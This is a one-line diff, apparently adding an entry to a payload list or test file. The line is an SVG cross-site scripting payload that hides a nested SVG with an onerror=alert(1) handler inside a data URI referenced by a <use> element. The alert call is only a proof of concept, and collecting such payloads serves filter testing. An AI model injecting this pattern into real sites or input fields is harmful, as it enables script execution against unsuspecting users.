@@ -1,0 +1,1 @@
+<svg><use href="data:image/svg+xml,<svg id=x xmlns=http://www.w3.org/2000/svg><image href=1 onerror=alert(1) /></svg>#x" />
